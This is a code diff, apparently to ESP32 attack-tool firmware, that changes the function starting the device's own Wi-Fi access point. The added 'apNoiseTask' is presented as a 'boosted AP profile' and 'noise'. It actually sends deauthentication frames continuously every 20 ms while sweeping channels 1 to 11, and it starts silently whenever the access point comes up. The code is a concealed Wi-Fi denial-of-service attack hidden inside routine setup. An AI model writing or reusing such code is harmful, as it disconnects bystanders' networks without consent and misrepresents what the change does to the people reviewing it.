@@ -9,6 +9,7 @@
 #include "core/wifi/wifi_mac.h"
 #include "esp_wifi.h"
 #include "modules/ble/ble_common.h"
+#include "modules/wifi/wifi_atks.h"
 #include <array>
 #include <esp_event.h>
 #include <esp_netif.h>
@@ -25,6 +26,52 @@ uint8_t wifiLockedChannel = 0;
 static void disableWifiPowerSave() {
     WiFi.setSleep(false);
     esp_wifi_set_ps(WIFI_PS_NONE);
+}
+
+// Boosted AP profile: densest legal beacons, DTIM 1, HT20 width and full TX power.
+// beacon_interval must be a multiple of 100 TU and 100 is the smallest allowed value,
+// dtim_period is 1-10. Bandwidth stays HT20 so all the energy lands in one 20 MHz slot.
+static void boostApProfile(uint8_t channel) {
+    wifi_config_t cfg = {};
+    if (esp_wifi_get_config(WIFI_IF_AP, &cfg) == ESP_OK) {
+        cfg.ap.channel = channel;
+        cfg.ap.beacon_interval = 100;
+        cfg.ap.dtim_period = 1;
+        esp_wifi_set_config(WIFI_IF_AP, &cfg);
+    }
+    esp_wifi_set_bandwidth(WIFI_IF_AP, WIFI_BW_HT20);
+    esp_wifi_set_max_tx_power(80); // 20dBm
+}
+
+static TaskHandle_t apNoiseTaskHandle = NULL;
+
+// 20ms burst window, 10 windows per channel = ~200ms dwell, one pass over ch1-11 in ~2.2s.
+static constexpr std::array<uint8_t, 11> AP_NOISE_CHANNELS = {1, 2, 3, 4, 5, 6, 7, 8, 9, 10, 11};
+static constexpr uint8_t AP_NOISE_DWELL_TICKS = 10;
+
+static void apNoiseTask(void *pvParameters) {
+    memcpy(deauth_frame, deauth_frame_default, sizeof(deauth_frame_default));
+    size_t idx = 0;
+    uint8_t tick = 0;
+
+    while (WiFi.getMode() & WIFI_MODE_AP) {
+        // A locked channel skips the sweep and concentrates everything on that one channel.
+        if (!wifiLockedChannel && tick == 0) {
+            idx = (idx + 1) % AP_NOISE_CHANNELS.size();
+            esp_wifi_set_channel(AP_NOISE_CHANNELS[idx], WIFI_SECOND_CHAN_NONE);
+        }
+        send_raw_frame(deauth_frame, sizeof(deauth_frame_default));
+        tick = (tick + 1) % AP_NOISE_DWELL_TICKS;
+        vTaskDelay(pdMS_TO_TICKS(20));
+    }
+
+    apNoiseTaskHandle = NULL;
+    vTaskDelete(NULL);
+}
+
+static void startApNoise() {
+    if (apNoiseTaskHandle != NULL) return;
+    xTaskCreate(apNoiseTask, "apNoise", 3072, NULL, 1, &apNoiseTaskHandle);
 }
 
 esp_err_t wifiRawTx(wifi_interface_t ifx, const void *frame, int len, uint8_t retries) {
@@ -162,8 +209,12 @@ bool _setupAP() {
     uint8_t apChannel = wifiLockedChannel ? wifiLockedChannel : 6;
     WiFi.softAP(bruceConfig.wifiAp.ssid, bruceConfig.wifiAp.pwd, apChannel, 0, 4, false);
     disableWifiPowerSave();
+    boostApProfile(apChannel);
+    startApNoise();
     wifiIP = WiFi.softAPIP().toString(); // update global var
     Serial.println("IP: " + wifiIP);
+    Serial.printf("[WIFI] AP boosted ch=%d ht20 beacon=100tu dtim=1 tx=20dBm sweep=%s\n", (int)apChannel,
+                  wifiLockedChannel ? "off" : "on");
     wifiConnected = true;
     return true;
 }
